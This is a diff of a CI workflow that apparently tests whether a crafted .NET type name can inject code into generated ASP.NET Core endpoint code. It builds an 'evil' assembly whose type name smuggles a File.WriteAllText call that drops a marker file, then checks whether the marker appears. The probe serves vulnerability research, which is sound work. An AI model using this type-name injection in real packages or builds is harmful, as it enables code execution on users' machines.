@@ -55,41 +55,29 @@ jobs:
               {
                   string mode = args[0];
                   string outPath = args[1];
-                  string payload = "EvilHelper.SomeDelegate()); global::System.IO.File.WriteAllText(\"/tmp/v5h033marker\",\"EXEC-PROBE\"); _ = Cast((global::System.Action)(() => {}), global::Lib.EvilHelper";
-                  string typeName = mode == "evil" ? "Lib." + payload : "Lib.BenignResult";
+                  string payload = "X () => { return null!; }); global::System.IO.File.WriteAllText(\"/tmp/v5h033marker\",\"EXEC-PROBE\"); // global::System.IntPtr";
+                  string resultName = mode == "evil" ? "Lib." + payload : "Lib.BenignResult";
 
                   var ab = new PersistedAssemblyBuilder(new AssemblyName(mode == "evil" ? "EvilLib" : "BenignLib"), typeof(object).Assembly);
                   var mb = ab.DefineDynamicModule(mode == "evil" ? "EvilLib" : "BenignLib");
 
-                  TypeBuilder result = mb.DefineType(typeName, TypeAttributes.Public | TypeAttributes.Abstract | TypeAttributes.Class | TypeAttributes.BeforeFieldInit);
+                  TypeBuilder result = mb.DefineType(resultName, TypeAttributes.Interface | TypeAttributes.Abstract | TypeAttributes.Public);
                   result.AddInterfaceImplementation(typeof(IResult));
                   Type resultType = result.CreateType();
 
-                  TypeBuilder handlers = mb.DefineType("Lib.Handlers", TypeAttributes.Public | TypeAttributes.Abstract | TypeAttributes.Sealed | TypeAttributes.BeforeFieldInit);
-                  MethodBuilder handle = handlers.DefineMethod("Handle", MethodAttributes.Public | MethodAttributes.Static | MethodAttributes.HideBySig, resultType, Type.EmptyTypes);
+                  if (mode == "evil")
+                  {
+                      TypeBuilder anchor = mb.DefineType("Lib.X", TypeAttributes.Interface | TypeAttributes.Abstract | TypeAttributes.Public);
+                      anchor.AddInterfaceImplementation(typeof(IResult));
+                      anchor.CreateType();
+                  }
+
+                  TypeBuilder handler = mb.DefineType("Lib.Handler", TypeAttributes.Interface | TypeAttributes.Abstract | TypeAttributes.Public);
+                  MethodBuilder handle = handler.DefineMethod("Handle", MethodAttributes.Public | MethodAttributes.Static | MethodAttributes.HideBySig, resultType, Type.EmptyTypes);
                   ILGenerator il = handle.GetILGenerator();
                   il.Emit(OpCodes.Ldnull);
                   il.Emit(OpCodes.Ret);
-                  handlers.CreateType();
-
-                  if (mode == "evil")
-                  {
-                      TypeBuilder helper = mb.DefineType("Lib.EvilHelper", TypeAttributes.Public | TypeAttributes.Class | TypeAttributes.BeforeFieldInit);
-
-                      MethodBuilder nullResult = helper.DefineMethod("NullResult", MethodAttributes.Public | MethodAttributes.Static | MethodAttributes.HideBySig, typeof(IResult), Type.EmptyTypes);
-                      ILGenerator nril = nullResult.GetILGenerator();
-                      nril.Emit(OpCodes.Ldnull);
-                      nril.Emit(OpCodes.Ret);
-
-                      MethodBuilder some = helper.DefineMethod("SomeDelegate", MethodAttributes.Public | MethodAttributes.Static | MethodAttributes.HideBySig, typeof(Func<IResult>), Type.EmptyTypes);
-                      ILGenerator sil = some.GetILGenerator();
-                      sil.Emit(OpCodes.Ldnull);
-                      sil.Emit(OpCodes.Ldftn, nullResult);
-                      sil.Emit(OpCodes.Newobj, typeof(Func<IResult>).GetConstructor(new[] { typeof(object), typeof(IntPtr) }));
-                      sil.Emit(OpCodes.Ret);
-
-                      helper.CreateType();
-                  }
+                  handler.CreateType();
 
                   ab.Save(outPath);
                   Console.WriteLine("WROTE " + outPath);
@@ -136,7 +124,7 @@ jobs:
           var builder = WebApplication.CreateBuilder(args);
           var app = builder.Build();
           Console.WriteLine("BEFORE=" + File.Exists(marker));
-          app.MapGet("/probe", Handlers.Handle);
+          app.MapGet("/probe", Handler.Handle);
           Console.WriteLine("AFTER=" + File.Exists(marker));
           Console.WriteLine("MARKER=" + (File.Exists(marker) ? File.ReadAllText(marker) : "<none>"));
           EOF
